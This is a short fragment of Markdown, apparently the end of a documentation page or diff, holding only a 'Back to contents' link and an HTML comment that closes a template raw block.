 [↑ Back to contents](#contents)
+<!-- {% endraw %} -->
